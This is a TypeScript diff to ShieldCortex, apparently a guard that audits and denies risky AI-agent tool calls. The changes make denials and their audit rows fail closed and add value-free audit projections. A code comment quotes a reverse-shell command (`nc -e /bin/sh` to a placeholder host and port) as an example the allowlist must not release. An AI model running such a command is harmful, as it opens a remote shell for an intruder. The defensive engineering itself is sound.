+/** One deny path's work, run by `denyWithAudit` in this order. */
+interface DenyWithAudit {
+  /** The call the row is for. */
+  call: CallAuditContext;
+  /** Names the path in the "audit failed" warning. */
+  label: string;
+  /** Work that comes before the row on this path (a log line, the deny cache). */
+  before?: () => void;
+  /** The audit row. Built inside the guard, so building it cannot escape either. */
+  row: () => InterceptAuditEntry;
+  /** Work between the row and the denial (a log line, the deny cache). */
+  after?: () => void;
+  /** The denial. A value that is not a `ShieldCortex:` string, or a throw,
+   *  becomes {@link DENIAL_FALLBACK}. */
+  denial: () => string;
+}
+
 export function createInterceptor(
   config: InterceptorConfig,
   pipeline: PipelineRunner,
@@ -2011,6 +2362,52 @@ export function createInterceptor(
     });
   }
 
+  /** #1273: write `row()` for `call`. A failure anywhere in the write —
+   *  building the row, the binding, the session key, a sink — is reported on
+   *  a guarded warning and never rethrown. Every denial writes through this,
+   *  as does the one allow branch whose merged behaviour already swallowed
+   *  (#1272, the action-guard approver error under an allowing policy). */
+  function emitAuditGuarded(row: () => InterceptAuditEntry, call: CallAuditContext, label: string, decision: FailureAction): void {
+    try {
+      emitAudit(row(), call);
+    } catch (auditErr) {
+      try {
+        log.warn(`[shieldcortex] ${label} audit failed (${decision}): ${auditFaultText(auditErr)}`);
+      } catch { /* the decision still applies */ }
+    }
+  }
+
+  /** #1273: the one way a ShieldCortex denial leaves this interceptor. Runs
+   *  the path's work in order — `before`, the row, `after` — each unable to
+   *  stop what follows, then throws the denial. Never returns. */
+  function denyWithAudit(d: DenyWithAudit): never {
+    try { d.before?.(); } catch { /* diagnostics only; the denial still applies */ }
+    emitAuditGuarded(d.row, d.call, d.label, 'deny');
+    try { d.after?.(); } catch { /* diagnostics only; the denial still applies */ }
+    let message = DENIAL_FALLBACK;
+    try {
+      const text = d.denial();
+      if (typeof text === 'string' && text.startsWith('ShieldCortex:')) message = text;
+    } catch { /* the fixed denial */ }
+    throw new Error(message);
+  }
+
+  /** #1273: a step between a FINAL verdict (`isFinalShape`) and its denial.
+   *  On a final verdict a failure is reported on a guarded warning and the
+   *  step yields `fallback()`; the denial still follows. On any other verdict
+   *  `fn` runs bare, so its failures escape exactly as before. */
+  function bestEffort<T>(final: boolean, what: string, fn: () => T, fallback: () => T): T {
+    if (!final) return fn();
+    try {
+      return fn();
+    } catch (err) {
+      try {
+        log.warn(`[shieldcortex] ${what} failed on a final verdict (the denial still applies): ${auditFaultText(err)}`);
+      } catch { /* the denial still applies */ }
+      return fallback();
+    }
+  }
+
   /**
    * #372 — hang a one-shot decision writer on a minted approval card.
    *
@@ -2082,6 +2479,27 @@ export function createInterceptor(
       // #517: files a `$(cat …)` substitution spliced into the scanned command.
       ...(v.expandedSubstitutions && v.expandedSubstitutions.length > 0 ? { expandedSubstitutions: v.expandedSubstitutions } : {}),
       // #1025: audit-only native-exec observation, rebuilt from enums.
+      ...nativeExecField(v),
+    };
+  }
+
+  /** #1259 (Sol round-2 blocker A): the gated-path base for a verdict whose
+   *  projection is `'value-free'` (`persistenceAuditProjection`). Same allow-list
+   *  discipline as {@link benignObservationEntry}: fixed fields, enums, bounded
+   *  rule names and dropped key NAMES only. No `summariseToolArgs` preview, no
+   *  `matches` spans, no `reviewedScripts`/`expandedSubstitutions`, no
+   *  package-vetting names. Paired with an arg-free call context, so the #224
+   *  `actionKey` is the normalised tool name and nothing else. */
+  function persistenceLiftAuditBase(toolName: string, v: ToolGuardVerdictLike): Omit<InterceptAuditEntry, 'action' | 'outcome'> {
+    return {
+      type: 'intercept', tool: toolName,
+      severity: v.decision === 'allow' ? 'low' : 'high',
+      // Names only: the verdict's rule names plus the pre-lift ones.
+      firewallResult: 'ACTION_GUARD',
+      threats: ruleNamesOnly([...new Set([...(v.signals ?? []), ...(v.persistenceLift?.signals ?? [])])]),
+      anomalyScore: v.decision === 'block' ? 1 : v.decision === 'allow' ? 0.1 : 0.6,
+      trustScore: 0, sensitivityLevel: 'INTERNAL', fragmentationScore: null, pipelineDurationMs: 0,
+      preview: `${toolName} :: persistence`.slice(0, 200), ts: new Date().toISOString(),
       ...nativeExecField(v),
     };
   }
@@ -2197,10 +2615,33 @@ export function createInterceptor(
       });
       // A decision we cannot read is not a decision. Falling back to null puts
       // the call on the pre-#143 path, which asks the human.
-      if (!decision || typeof decision.outcome !== 'string') return null;
-      return decision;
+      // #1273: `outcome` and `reason` are read once, here, so no later read of
+      // them can throw; the record and the timeout flag stay lazy, read where
+      // they always were.
+      const outcome = decision ? decision.outcome : undefined;
+      if (!decision || typeof outcome !== 'string') return null;
+      // A reason that cannot be read costs the explanation, not the decision,
+      // except for a pre-clear, which is then no broker decision: the broker
+      // never releases a call without its reason.
+      let reason: string;
+      try {
+        reason = String(decision.reason);
+      } catch {
+        if (outcome === 'pre_clear') return null;
+        reason = BROKER_REASON_UNAVAILABLE;
+        try {
+          log.warn(`[shieldcortex] approval broker reason unavailable — keeping its ${outcome} decision for ${context.toolName}`);
+        } catch { /* the decision still applies */ }
+      }
+      return {
+        outcome: outcome as BrokerDecisionLike['outcome'],
+        reason,
+        get canAutoApproveOnTimeout() { return decision.canAutoApproveOnTimeout; },
+        get audit() { return decision.audit; },
+      };
     } catch (err) {
-      log.warn(`[shieldcortex] ⚠️ approval broker error: ${err instanceof Error ? err.message : err} — holding for the operator`);
+      // #1273: a Symbol must not make this formatting throw past the hold.
+      log.warn(`[shieldcortex] ⚠️ approval broker error: ${thrownText(err)} — holding for the operator`);
       return null;
     }
   }
@@ -2233,6 +2674,7 @@ export function createInterceptor(
   async function resolveReadinessGate(
     toolName: string,
     call: CallAuditContext,
+    opts: { valueFree?: boolean } = {},
   ): Promise<{
     whenReady: boolean;
     shadow: boolean;
@@ -2259,9 +2701,12 @@ export function createInterceptor(
       const shadow = resolved.mode === 'shadow';
       // r9 (T5): the notify row is written after `await announce`; it is
       // stamped with THIS call's session, args and pin.
+      // #1259 (Sol P2-2): for a call whose rows are value-free (a persistence
+      // lift of an otherwise unaudited call), the transition row binds empty
+      // args too — same session, same pin, the fixed notice preview.
       let sessionKey: string | undefined;
       try { sessionKey = options?.sessionGuard?.keyFor(call.sessionId) ?? undefined; } catch { /* unkeyed row */ }
-      const notifyCtx: CapturedAuditContext = { sessionKey, args: call.args, readinessPin: pin };
+      const notifyCtx: CapturedAuditContext = { sessionKey, args: opts.valueFree ? {} : call.args, readinessPin: pin };
       if (resolved.tamper) {
         log.warn(`[shieldcortex] ⚠️ enforce-when-ready: readiness tamper signal — ${String(resolved.tamper).slice(0, 300)}. Recorded; run \`shieldcortex doctor\`.`);
       }
@@ -2363,12 +2808,15 @@ export function createInterceptor(
 
     // 1. Catastrophic — hard deny, always.
     if (fallbackCatastrophicMatch(context.arguments)) {
-      emitAudit({
-        ...degradedBase, severity: 'critical', threats: ['fallback-scan'], anomalyScore: 1,
-        action: 'auto_deny', outcome: 'auto_denied',
-      }, call);
-      log.warn(`[shieldcortex] action-guard UNAVAILABLE (${reason}) and fallback scan matched a catastrophic pattern — DENYING ${context.toolName} (fail-closed, WS2)`);
-      throw new Error(`ShieldCortex: tool call blocked — action guard unavailable (${reason}), fallback catastrophic scan matched`);
+      denyWithAudit({
+        call, label: 'action-guard fallback (catastrophic)',
+        row: () => ({
+          ...degradedBase, severity: 'critical', threats: ['fallback-scan'], anomalyScore: 1,
+          action: 'auto_deny', outcome: 'auto_denied',
+        }),
+        after: () => log.warn(`[shieldcortex] action-guard UNAVAILABLE (${reason}) and fallback scan matched a catastrophic pattern — DENYING ${context.toolName} (fail-closed, WS2)`),
+        denial: () => `ShieldCortex: tool call blocked — action guard unavailable (${reason}), fallback catastrophic scan matched`,
+      });
     }
 
     // 2. Dangerous — route through failurePolicy (the "can't obtain a verdict"
@@ -2395,11 +2843,15 @@ export function createInterceptor(
       // #509 r5: never for the self-protection floor — an evaluator outage is
       // not a way to write the guard's own state.
       const failAction: FailureAction = config.failurePolicy.high === 'allow' && !selfProtectSignal ? 'allow' : 'deny';
-      emitAudit({ ...dBase, action: 'gate_degraded', outcome: failAction === 'deny' ? 'failure_denied' : 'failure_allowed' }, call);
       if (failAction === 'deny') {
-        log.warn(`[shieldcortex] action-guard UNAVAILABLE (${reason}) and fallback matched a DANGEROUS op [${dangerousSignal}] — DENYING ${context.toolName} (fail-closed, failure policy: deny)`);
-        throw new Error(`ShieldCortex: tool call blocked — action guard unavailable (${reason}), dangerous fallback match [${dangerousSignal}], failure policy: deny`);
+        denyWithAudit({
+          call, label: 'action-guard fallback (dangerous)',
+          row: () => ({ ...dBase, action: 'gate_degraded', outcome: 'failure_denied' }),
+          after: () => log.warn(`[shieldcortex] action-guard UNAVAILABLE (${reason}) and fallback matched a DANGEROUS op [${dangerousSignal}] — DENYING ${context.toolName} (fail-closed, failure policy: deny)`),
+          denial: () => `ShieldCortex: tool call blocked — action guard unavailable (${reason}), dangerous fallback match [${dangerousSignal}], failure policy: deny`,
+        });
       }
+      emitAudit({ ...dBase, action: 'gate_degraded', outcome: 'failure_allowed' }, call);
       return;
     }
 
@@ -2418,28 +2870,45 @@ export function createInterceptor(
     // be unwired or throw). A freeze is a HARD control and must bind regardless
     // of the guard's own state; running it only after a successful evaluation
     // would let a frozen action through the guard-unavailable path. Unscoped
-    // calls return null and cost nothing; a THROW is treated as no-lease (a
-    // broken lease layer must not deny everything); state unreadability fails
-    // closed to 'unknown' inside the store.
-    let leaseGate: {
-      scope: string; decision: { verdict: string; reason: string };
-      acquired?: boolean; ledgerChanged?: { fromHash: string; toHash: string };
-    } | null = null;
+    // calls return null and cost nothing; a THROW (or a rejected promise) is
+    // treated as no-lease (a broken lease layer must not deny everything);
+    // state unreadability fails closed to 'unknown' inside the store. #854:
+    // the cross-plane proof that may follow a `held` verdict catches its own
+    // failures and resolves to that original refusal, so a failed proof can
+    // never reach this no-lease path.
+    let leaseGate: ActionLeaseGateResult | null = null;
     try {
-      leaseGate = options?.checkActionLease?.(context.toolName, context.arguments || {}, context.sessionId) ?? null;
-      if (leaseGate?.ledgerChanged) {
+      leaseGate = (await options?.checkActionLease?.(context.toolName, context.arguments || {}, context.sessionId, {
+        ...(context.sessionKey ? { sessionKey: context.sessionKey } : {}),
+        ...(context.agentId ? { agentId: context.agentId } : {}),
+      })) ?? null;
+      const warnLedgerChanged = (changed: NonNullable<ActionLeaseGateResult['ledgerChanged']>): void => {
         log.warn(
-          `[shieldcortex] DECISIONS.md changed since last read (${leaseGate.ledgerChanged.fromHash.slice(0, 12)} → ${leaseGate.ledgerChanged.toHash.slice(0, 12)}) — tamper evidence, review the ledger`,
+          `[shieldcortex] DECISIONS.md changed since last read (${changed.fromHash.slice(0, 12)} → ` +
+          (changed.viaHash ? `${changed.viaHash.slice(0, 12)} → ` : '') +
+          `${changed.toHash.slice(0, 12)}` +
+          (changed.later
+            ? `; then ${changed.later.fromHash.slice(0, 12)} → ${changed.later.toHash.slice(0, 12)}`
+            : '') +
+          `) — tamper evidence, review the ledger`,
         );
-      }
+      };
       if (leaseGate && leaseGate.decision.verdict !== 'allow') {
-        emitAudit({
-          ...guardAuditBase(context.toolName, { decision: 'block', severity: 'high', family: 'exec', action: `session-lease:${leaseGate.scope}`, reason: leaseGate.decision.reason, signals: ['session-lease', leaseGate.decision.verdict] } as ToolGuardVerdictLike, `${context.toolName} :: ${summariseToolArgs(context.arguments)}`),
-          action: 'auto_deny', outcome: 'auto_denied',
-        }, call);
-        log.warn(`[shieldcortex] action-guard SESSION-LEASE refused ${context.toolName} [${leaseGate.scope}/${leaseGate.decision.verdict}]: ${leaseGate.decision.reason}`);
-        throw new Error(`ShieldCortex: tool call blocked — ${leaseGate.decision.reason}`);
+        // #1273: on a refusal the tamper warning rides inside the helper — a
+        // throw from it would land in the catch below and drop the refusal.
+        const refused = leaseGate;
+        denyWithAudit({
+          call, label: 'session lease',
+          before: () => { if (refused.ledgerChanged) warnLedgerChanged(refused.ledgerChanged); },
+          row: () => ({
+            ...guardAuditBase(context.toolName, { decision: 'block', severity: 'high', family: 'exec', action: `session-lease:${refused.scope}`, reason: refused.decision.reason, signals: ['session-lease', refused.decision.verdict] } as ToolGuardVerdictLike, `${context.toolName} :: ${summariseToolArgs(context.arguments)}`),
+            action: 'auto_deny', outcome: 'auto_denied',
+          }),
+          after: () => log.warn(`[shieldcortex] action-guard SESSION-LEASE refused ${context.toolName} [${refused.scope}/${refused.decision.verdict}]: ${refused.decision.reason}`),
+          denial: () => `ShieldCortex: tool call blocked — ${refused.decision.reason}`,
+        });
       }
+      if (leaseGate?.ledgerChanged) warnLedgerChanged(leaseGate.ledgerChanged);
     } catch (err) {
       // A ShieldCortex refusal must propagate; a lease-layer malfunction must not.
       if (err instanceof Error && err.message.startsWith('ShieldCortex:')) throw err;
@@ -2468,9 +2937,45 @@ export function createInterceptor(
         ...nativeProvenanceOptions(context, nativeBudget),
       });
     } catch (err) {
-      handleGuardUnavailable(context, `action-guard error: ${err instanceof Error ? err.message : err}`, call);
+      // #1273: thrownText, so a Symbol from the evaluator still reaches the
+      // fail-closed fallback instead of throwing here.
+      handleGuardUnavailable(context, `action-guard error: ${thrownText(err)}`, call);
       return;
     }
+
+    // #1273: from here a FINAL verdict (`isFinalShape`) is denied whatever
+    // happens on the way. `settle` checks the verdict as it now stands; when it
+    // is final, `v` becomes a plain copy (so no later read of it can throw) and
+    // every step below that could still throw runs through `bestEffort`. A
+    // field that cannot be read is left out of the copy, and its rows then use
+    // the value-free projection, the least argument data. Any other verdict is
+    // left exactly as it was.
+    let final = false;
+    let verdictPartial = false;
+    /** `subject` as a plain copy, its deciding fields as first read, when it
+     *  is final with `decisionOf(decision)` as its decision; else null (not
+     *  known to be final, or no verdict at all: nothing changes). */
+    const finalCopy = (subject: ToolGuardVerdictLike | undefined, decisionOf: (d: unknown) => unknown = d => d): ToolGuardVerdictLike | null => {
+      let decision: unknown;
+      let severity: unknown;
+      let signals: unknown;
+      try {
+        ({ decision, severity, signals } = subject as ToolGuardVerdictLike);
+        if (!isFinalShape(decisionOf(decision), severity, signals, context.requireApproval)) return null;
+        if (Array.isArray(signals)) signals = [...signals];
+      } catch { return null; }
+      const copy = plainVerdict(subject as ToolGuardVerdictLike);
+      const out = { ...copy.verdict, decision, severity, signals } as ToolGuardVerdictLike;
+      if (!isFinalShape(decisionOf(out.decision), out.severity, out.signals, context.requireApproval)) return null;
+      verdictPartial = verdictPartial || copy.partial;
+      return out;
+    };
+    const settle = (): void => {
+      const out = finalCopy(v);
+      final = out !== null;
+      if (out) v = out;
+    };
+    settle();
 
     // #889: pre-install package vetting. Runs only for a call the guard has not
     // already refused, only does network work when the command names a package
@@ -2484,13 +2989,50 @@ export function createInterceptor(
     if (vettingRuntime && !(v.decision === 'block' && v.severity === 'catastrophic')) {
       try {
         vetting = await vettingRuntime.vet(context.toolName, context.arguments || {}, actionGuardCfg.packageVetting);
-        if (vetting) v = vettingRuntime.apply(v, vetting);
+        if (vetting) {
+          // #1273: a verdict that is already final is handed to `apply` only
+          // as a separate shallow copy: its deciding fields (decision,
+          // severity, the signals array and its entries) are its own, so an
+          // edit to the argument cannot change the retained denial. Nested
+          // evidence objects (matches, records) are not deep-copied and feed
+          // only the audit row.
+          const vetted = vettingRuntime.apply(final ? separateCopy(v) : v, vetting);
+          if (!final) {
+            v = vetted;
+            settle();
+          } else {
+            // #1273: a verdict that is already final is replaced only by a
+            // readable final copy of the vetted one. Anything else (including
+            // no verdict) keeps the final verdict as it was, and the
+            // replacement is not read again.
+            const out = finalCopy(vetted);
+            if (out) {
+              v = out;
+            } else {
+              try {
+                log.warn(`[shieldcortex] package vetting returned a verdict that cannot be used for ${context.toolName}; the final verdict stands`);
+              } catch { /* the final verdict still stands */ }
+            }
+          }
+        }
       } catch {
         vetting = null;
       }
     }
-    const vettingAudit = vetting && vetting.audit.length > 0 ? { packageVetting: vetting.audit } : {};
-    const vettingReasons = vetting && !vetting.malicious ? vetting.reasons : undefined;
+    // #1259: did the persistence gate's ask survive vetting unchanged? A
+    // known-malicious package re-gates the call on its own merits; a
+    // non-malicious finding changes neither decision nor severity.
+    // #1273: on a final verdict an unreadable vetting record counts as no
+    // vetting record.
+    const { vettingAudit, liftIntact, vettingReasons } = bestEffort(final, 'package vetting record', () => ({
+      vettingAudit: vetting && vetting.audit.length > 0 ? { packageVetting: vetting.audit } : {},
+      liftIntact: v.decision === 'require_approval' && v.severity === 'dangerous' && !(vetting && vetting.malicious),
+      vettingReasons: vetting && !vetting.malicious ? vetting.reasons : undefined,
+    }), () => ({
+      vettingAudit: {},
+      liftIntact: v.decision === 'require_approval' && v.severity === 'dangerous',
+      vettingReasons: undefined,
+    }));
 
 
     // #233: a prompt injection detected on the CONVERSATION path earlier in this
@@ -2527,16 +3069,36 @@ export function createInterceptor(
         tainted: true,
       });
       if (esc.escalated) {
-        log.warn(
-          `[shieldcortex] action-guard ESCALATED ${context.toolName}: ${v.decision} → ${esc.decision} (tainted session: ${taint.reason})`,
-        );
+        // #1273: is the escalated verdict final (the floor, or a terminal
+        // block)? Then the verdict and the taint reason are plain copies and
+        // the warning is best-effort. The evidence and its order are unchanged.
+        let escFinal = final;
+        if (!escFinal) {
+          const out = finalCopy(v, () => esc.decision);
+          if (out) { v = out; escFinal = true; }
+        }
+        if (escFinal) {
+          const held = taint;
+          taint = { reason: bestEffort(true, 'taint reason', () => String(held.reason), () => 'unreadable') };
+        }
+        const tainted = taint;
+        bestEffort(escFinal, 'escalation warning', () => log.warn(
+          `[shieldcortex] action-guard ESCALATED ${context.toolName}: ${v.decision} → ${esc.decision} (tainted session: ${tainted.reason})`,
+        ), () => undefined);
         // Recorded STRUCTURALLY, not just in the reason string: the audit entry
         // has no reason field, so an escalation folded into the verdict text
         // would vanish from the durable record — invisible in exactly the
         // forensic view that needs it.
         escalation = { by: 'session-taint', from: v.decision, to: esc.decision, reason: taint.reason };
         taintMintedBlock = esc.decision === 'block';
-        v = { ...v, decision: esc.decision, reason: `${v.reason} — ESCALATED by tainted session: ${taint.reason}` };
+        const before = v;
+        v = {
+          ...v,
+          decision: esc.decision,
+          reason: bestEffort(escFinal, 'escalation reason', () => `${before.reason} — ESCALATED by tainted session: ${tainted.reason}`,
+            () => `ESCALATED by tainted session: ${tainted.reason}`),
+        };
+        if (escFinal) settle();
       }
     }
     // #1025: record this call's write/compile targets after its own
@@ -2554,9 +3116,10 @@ export function createInterceptor(
     // own outcome rather than minting a row of its own, so a drifted benign
     // allow stays a single row and volume discipline holds. `auditAllows:false`
     // opts out with the rest of the recognised-allow stream.
-    const drift = v.contractDrift && v.contractDrift.droppedKeys.length > 0
+    // #1273: on a final verdict an unreadable drift record is no drift record.
+    const drift = bestEffort(final, 'contract drift record', () => (v.contractDrift && v.contractDrift.droppedKeys.length > 0
       ? { contractDrift: v.contractDrift }
-      : undefined;
+      : undefined), () => undefined);
     if (v.decision === 'allow' && drift && actionGuardCfg.auditAllows !== false) {
       const d = drift.contractDrift;
       // #594: the clause after the contract label names the judging revision
@@ -2572,7 +3135,49 @@ export function createInterceptor(
     // evaluation, before any verdict is applied — exactly where the hook does.
     // Every row below is written from `call`, this call's own context
     // (#509 r10) — nothing a call running during this await can touch.
-    const gate = await resolveReadinessGate(context.toolName, call);
+    // #1259 (Sol P2-1, Opus N1): the audit projection for a call the exec
+    // persistence gate raised, decided from its pre-lift verdict — before the
+    // readiness gate, whose transition row is one of this call's rows (P2-2).
+    //
+    // #1273: two verdicts are final here, whatever readiness says, so a failure
+    // in this audit/readiness step must not replace them:
+    //  - a catastrophic/critical block (`terminalBlock`, enforced below before
+    //    any readiness-dependent exit);
+    //  - a self-protection verdict with no approver: shadow, advisory,
+    //    autoApprove and pre-clear all skip it, and the unattended exit denies
+    //    it whatever the failure policy says.
+    // Every other verdict depends on readiness (shadow, tally), and its
+    // failure escapes exactly as before.
+    const terminalBlock = v.decision === 'block'
+      && (v.severity === 'catastrophic' || v.severity === 'critical');
+    const unattendedFloor = v.decision !== 'allow' && isSelfProtectionVerdict(v.signals) && typeof context.requireApproval !== 'function';
+    const finalBeforeReadiness = terminalBlock || unattendedFloor;
+    let persistenceProjection: PersistenceAuditProjection = 'normal';
+    let projected = false;
+    let gate: Awaited<ReturnType<typeof resolveReadinessGate>>;
+    try {
+      // A final verdict with a field that could not be read (`settle`) takes
+      // the least-data projection, as a projection that cannot run does below.
+      persistenceProjection = verdictPartial ? 'value-free' : persistenceAuditProjection(v, {
+        auditAllows: actionGuardCfg.auditAllows !== false,
+        tainted: taint !== null,
+        liftIntact,
+      });
+      projected = true;
+      gate = await resolveReadinessGate(context.toolName, call, { valueFree: persistenceProjection === 'value-free' });
+    } catch (err) {
+      if (!finalBeforeReadiness) throw err;
+      // The pin is diagnostic: a denial written after a failed readiness step
+      // carries none. `gate` is the enforcing answer, which neither verdict
+      // reads.
+      call.readinessPin = undefined;
+      gate = { whenReady: false, shadow: false, pin: undefined };
+      // A projection that never ran must not record more argument data than
+      // any projection would: 'value-free' (fixed preview, rule names only,
+      // arg-free binding) is the least. If even that row cannot be built, the
+      // helper drops the row and still denies.
+      if (!projected) persistenceProjection = 'value-free';
+    }
 
     if (v.decision === 'allow') {
       // Issue #95: a RECOGNISED allow (the guard evaluated a known operation
@@ -2626,16 +3231,73 @@ export function createInterceptor(
       return;
     }
 
-    const preview = `${context.toolName} :: ${summariseToolArgs(context.arguments)}`;
-    const base = { ...guardAuditBase(context.toolName, v, preview), ...vettingAudit, ...(escalation ? { escalated: escalation } : {}), ...(drift ?? {}) };
+    // #1259: see `persistenceAuditProjection`. `'value-free'` — without the
+    // gate this call would have left no value-bearing row, so every row below
+    // (watch-only warning, approval outcomes, failure-policy, autoApprove,
+    // shadow, card decision, broker) is a fixed preview, rule names only and an
+    // arg-free #224 binding. `'evidence'` — it would have left one, so the
+    // normal rows are written with the pre-lift rule names and spans put back.
+    // That also holds for `'normal'` on a lifted verdict (Sol P2 / Opus N1 at
+    // 824f277c): a call re-gated after the guard — a known-malicious package —
+    // keeps the lower-tier names and spans main's row had. Audit row only: the
+    // live verdict, its signals and the decision are untouched.
+    // The approval CARD is built from the real arguments either way.
+    const valueFree = persistenceProjection === 'value-free';
+    // #1273: the audit base is audit-only. On the two final verdicts it is
+    // built inside the denial's row (the terminal block below, the unattended
+    // floor through `baseOf`), so a fault building it costs the row, not the
+    // denial, and the row's `ts` is sampled when the row is built. Every other
+    // path builds it once, after the terminal branch.
+    const gatedAuditBase = () => {
+      const pre = !valueFree ? v.persistenceLift : undefined;
+      const liftEvidence = pre
+        ? {
+          threats: [...new Set([...v.signals, ...(pre.signals ?? [])])],
+          ...(pre.matches && pre.matches.length > 0 ? { matches: [...(v.matches ?? []), ...pre.matches] } : {}),
+        }
+        : {};
+      const preview = valueFree
+        ? `${context.toolName} :: persistence`
+        : `${context.toolName} :: ${summariseToolArgs(context.arguments)}`;
+      return valueFree
+        ? { ...persistenceLiftAuditBase(context.toolName, v), ...(escalation ? { escalated: escalation } : {}), ...(drift ?? {}) }
+        : { ...guardAuditBase(context.toolName, v, preview), ...liftEvidence, ...vettingAudit, ...(escalation ? { escalated: escalation } : {}), ...(drift ?? {}) };
+    };
+    const rowCall: CallAuditContext = valueFree ? { ...call, args: {} } : call;
     const severity: Severity = v.severity === 'catastrophic' ? 'critical' : 'high';
 
-    // Catastrophic / exfil — hard block, always enforced when the guard is enabled.
+    // Catastrophic / exfil — hard block, always enforced when the guard is enabled
+    // (`terminalBlock`, decided above the readiness gate).
     // #436: the door-less throw is for that tier only. A schema rejection falls
     // through to requireApproval so the operator can still say yes. autoApprove
     // and enforce:false must not widen an unscanned call — they skip below.
-    const terminalBlock = v.decision === 'block'
-      && (v.severity === 'catastrophic' || v.severity === 'critical');
+    if (terminalBlock) {
+      // #227: release any lease this call minted early — a blocked action must
+      // not leave a hold on that scope (self-heals at TTL if release fails).
+      // #1273: reading the lease result is best-effort here too.
+      const lease = leaseGate;
+      if (lease && bestEffort(true, 'lease release', () => !!lease.acquired, () => false)) {
+        try { options?.releaseActionLease?.(context.toolName, context.arguments || {}, context.sessionId, lease); } catch { /* self-heals */ }
+      }
+      denyWithAudit({
+        call: rowCall, label: 'action-guard block',
+        row: () => ({ ...gatedAuditBase(), action: 'auto_deny', outcome: 'auto_denied' }),
+        // Surface the block to the gateway log (journald). Blocks are recorded in
+        // the ShieldCortex audit jsonl, but were otherwise invisible to an operator
+        // tailing the gateway; a denial — especially a false positive — must be seen.
+        after: () => log.warn(`[shieldcortex] action-guard BLOCKED ${context.toolName}: ${v.reason} [${v.signals.join(", ")}]`),
+        denial: () => `ShieldCortex: tool call blocked — ${v.reason}`,
+      });
+    }
+    // #1273: on the unattended self-protection floor the refusal is already
+    // decided, so its base is built only inside its denial's row (`baseOf`).
+    // Every other path builds it here, as before. No branch between here and
+    // that denial reads `base` on the floor: each is gated on !selfProtected.
+    let base!: ReturnType<typeof gatedAuditBase>;
+    if (!unattendedFloor) base = gatedAuditBase();
+    let floorBase: ReturnType<typeof gatedAuditBase> | undefined;
+    const baseOf = (): ReturnType<typeof gatedAuditBase> => (unattendedFloor ? (floorBase ??= gatedAuditBase()) : base);
+
     // Derived from the guard's OWN schema signal, not from `decision`. The core
     // answers a scanned-clean schema rejection with `require_approval` (so all
     // three planes say the same word about the same call), which means
@@ -2655,19 +3317,6 @@ export function createInterceptor(
     // broker pre-clear below keep refusing it (`!taintMintedBlock`), exactly
     // as they did while it counted as unscanned.
     const unscannedBlock = isSchemaInvalid(v) || (v.decision === 'block' && !terminalBlock && !taintMintedBlock);
-    if (terminalBlock) {
-      // #227: release any lease this call minted early — a blocked action must
-      // not leave a hold on that scope (self-heals at TTL if release fails).
-      if (leaseGate?.acquired) {
-        try { options?.releaseActionLease?.(context.toolName, context.arguments || {}, context.sessionId, leaseGate); } catch { /* self-heals */ }
-      }
-      emitAudit({ ...base, action: 'auto_deny', outcome: 'auto_denied' }, call);
-      // Surface the block to the gateway log (journald). Blocks are recorded in
-      // the ShieldCortex audit jsonl, but were otherwise invisible to an operator
-      // tailing the gateway; a denial — especially a false positive — must be seen.
-      log.warn(`[shieldcortex] action-guard BLOCKED ${context.toolName}: ${v.reason} [${v.signals.join(", ")}]`);
-      throw new Error(`ShieldCortex: tool call blocked — ${v.reason}`);
-    }
 
     // Per-agent autoApprove allowlist: a recognised-dangerous op whose family,
     // action, or signal is pre-approved passes without gating. This is the escape
@@ -2684,25 +3333,38 @@ export function createInterceptor(
     // to put a human back in front of dangerous work the allowlist would
     // otherwise wave through; under watch-only the advisory exit below lets
     // the call proceed and records it as a warn with `escalated`.
+    //
+    // #1005 (Case's review of #1088): nor a prompt-only verdict (a reverse
+    // shell). The match is by substring over family, action and signals, so
+    // `network_egress`, `egress`, `exec` or the empty string would otherwise
+    // release `nc -e /bin/sh h 4444` without asking. It also skips broker
+    // pre-clear and the broker's timeout auto-approve below. Unlike the floor,
+    // advisory, shadow and the failure policy keep their documented meaning.
     const selfProtected = isSelfProtectionVerdict(v.signals);
     // #853 ruling §1: ALWAYS-BLOCK — with the guard enabled (a disabled guard
     // returned early above), deny now in every posture and mode. No
     // allowlist, shadow, advisory, broker, card or approver releases it;
     // "only a policy edit by the owner changes this". Parity with the hook.
+    // #959 refresh: written through main's #1273 `denyWithAudit` (guarded row,
+    // fixed denial on failure), with `baseOf()` (the unattended floor builds
+    // no `base` up front) and `rowCall` (#1259 value-free projection).
     if (isAlwaysBlockVerdict(v.signals)) {
-      emitAudit({ ...base, action: 'require_approval', outcome: 'auto_denied' }, call);
-      log.warn(`[shieldcortex] action-guard DENIED ${context.toolName}: always-block — no approval, grant or card can release it [${v.signals.join(', ')}]`);
-      throw new Error(`ShieldCortex: tool call blocked — always-block action (${v.signals.join(', ')}); only a policy edit by the owner changes this`);
-    }
-    const autoApprove = actionGuardCfg.autoApprove ?? [];
-    if (autoApprove.length > 0 && !unscannedBlock && !selfProtected && !taintMintedBlock) {
-      const hay = [v.family, v.action, ...v.signals].map(s => String(s).toLowerCase());
-      const matched = autoApprove.some(a => {
-        const n = a.toLowerCase();
-        return hay.some(h => h === n || h.includes(n));
+      denyWithAudit({
+        call: rowCall, label: 'action-guard always-block',
+        row: () => ({ ...baseOf(), action: 'require_approval', outcome: 'auto_denied' }),
+        after: () => log.warn(`[shieldcortex] action-guard DENIED ${context.toolName}: always-block — no approval, grant or card can release it [${v.signals.join(', ')}]`),
+        denial: () => `ShieldCortex: tool call blocked — always-block action (${v.signals.join(', ')}); only a policy edit by the owner changes this`,
       });
-      if (matched) {
-        emitAudit({ ...base, action: 'require_approval', outcome: 'approved' }, call);
+    }
+    const promptOnly = isPromptOnlyVerdict(v.signals);
+    // read-secret-file (Option B): a read-origin credential card is released
+    // only by a human answer, exactly like a prompt-only verdict here.
+    const readOrigin = isReadOriginVerdict(v);
+    const humanOnly = promptOnly || readOrigin;
+    const autoApprove = actionGuardCfg.autoApprove ?? [];
+    if (autoApprove.length > 0 && !unscannedBlock && !selfProtected && !humanOnly && !taintMintedBlock) {
+      if (autoApproveCovers(autoApprove, v)) {
+        emitAudit({ ...base, action: 'require_approval', outcome: 'approved' }, rowCall);
         return;
       }
     }
@@ -2720,7 +3382,7 @@ export function createInterceptor(
     // scanned verdict and IS shadowed, with `escalated` on the row.
     if (gate.shadow && !unscannedBlock && !selfProtected) {
       const wouldOutcome = typeof context.requireApproval === 'function' ? 'would_hold' : 'would_block';
-      emitAudit({ ...base, action: 'require_approval', outcome: wouldOutcome, shadow: true, posture: 'enforce-when-ready' }, call);
+      emitAudit({ ...base, action: 'require_approval', outcome: wouldOutcome, shadow: true, posture: 'enforce-when-ready' }, rowCall);
       log.warn(
